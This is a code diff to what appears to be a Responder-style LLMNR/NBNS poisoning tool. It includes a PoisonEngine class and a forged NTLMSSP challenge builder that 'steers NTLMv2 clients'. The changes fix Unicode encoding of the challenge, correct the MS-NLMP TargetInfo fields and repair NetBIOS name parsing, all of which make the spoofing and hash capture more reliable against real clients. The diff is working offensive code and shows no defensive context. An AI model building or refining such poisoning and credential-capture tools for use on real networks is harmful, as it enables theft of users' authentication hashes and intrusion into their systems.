@@ -229,21 +229,22 @@ TYPE1, TYPE2, TYPE3 = 1, 2, 3
 
 
 def _target_info(target: str) -> bytes:
-    """MS-NLMP TargetInfo AV list. Sends the realistic full set + EOL —
-    impacket's v2 compute subscribes to `avg DnsHostname` (its table maps
-    type 3, where MS-NLMP canonical MsvAvDnsDomainName=3/MsvAvDnsHostName=4,
-    so both 3 and 4 ride along and every client finds what it wants)."""
+    """MS-NLMP TargetInfo AV list (UTF-16LE, canonical AV IDs + MsvAvEOL).
+
+    Because NTLMSSP_NEGOTIATE_UNICODE (0x00000001) is set in the challenge,
+    TargetName and every TargetInfo value must be UTF-16LE encoded.
+    """
     def av(t: int, v: bytes) -> bytes:
         return struct.pack("<HH", t, len(v)) + v
 
     node = (os.uname().nodename if hasattr(os, "uname") else target)
-    host = node.split(".")[0].encode("utf-8", "replace")[:62]
-    dom = target.encode("utf-8", "replace")[:62]
+    host = node.split(".")[0][:62].encode("utf-16le", "replace")
+    dom = target[:62].encode("utf-16le", "replace")
     return (
-        av(1, host)   # MsvAvNbComputerName (impacket "Hostname")
-        + av(2, dom)  # MsvAvNbDomainName (impacket "Domainname")
-        + av(3, dom)  # MS DnsDomainName (impacket "DnsHostname")
-        + av(4, host) # MS DnsHostName (impacket "DnsDomainname")
+        av(1, host)   # MsvAvNbComputerName
+        + av(2, dom)  # MsvAvNbDomainName
+        + av(3, host) # MsvAvDnsComputerName
+        + av(4, dom)  # MsvAvDnsDomainName
         + b"\x00\x00\x00\x00"
     )
 
@@ -251,14 +252,14 @@ def _target_info(target: str) -> bytes:
 def build_ntlmssp_challenge(challenge: bytes, target: str = "WORKGROUP") -> bytes:
     """NTLMSSP Type-2: NTLM (+extended security) — steers NTLMv2 clients."""
     flags = (
-        0x00000001   # NEGOTIATE_SIGN
-        | 0x00000004  # REQUEST_TARGET
-        | 0x00008000  # NEGOTIATE_ALWAYS_SIGN
-        | 0x00080000  # NEGOTIATE_EXTENDED_SECURITY -> v2
-        | 0x00100000  # TARGET_TYPE_DOMAIN
-        | 0x00200000  # NEGOTIATE_NTLM
+        0x00000001   # NTLMSSP_NEGOTIATE_UNICODE
+        | 0x00000004  # NTLMSSP_REQUEST_TARGET
+        | 0x00008000  # NTLMSSP_NEGOTIATE_ALWAYS_SIGN
+        | 0x00080000  # NTLMSSP_NEGOTIATE_EXTENDED_SECURITY -> v2
+        | 0x00100000  # NTLMSSP_TARGET_TYPE_DOMAIN
+        | 0x00200000  # NTLMSSP_NEGOTIATE_NTLM
     )
-    tname = target.encode("utf-8", "replace")
+    tname = target.encode("utf-16le", "replace")
     tinfo = _target_info(target)
     version = b"\x06\x00\x23\x05\x00\x66\x0f\x00"
     # Offsets are MS-NLMP-relative (message start): version present -> payload
@@ -459,8 +460,14 @@ class PoisonEngine:
                     pass
 
     def _question_name(self, data: bytes) -> str:
-        if self.proto == "nbns" and len(data) > 46:
-            return decode_netbios_name(data[13:49]).rstrip(" 0123456789ABCDEF")[:15].strip()
+        if self.proto == "nbns" and len(data) >= 45:
+            # decode_netbios_name returns 15-char name + 2-hex-char suffix byte.
+            # Slice off the fixed 2-char suffix before stripping spaces so names
+            # ending in hex digits (e.g. WPAD, NODE1, HOST-A) are never mangled.
+            decoded = decode_netbios_name(data[13:45])
+            if len(decoded) >= 2:
+                return decoded[:-2].rstrip(" ")
+            return ""
         if self.proto == "llmnr" and len(data) > 13:
             pos, labels = 12, []
             try:
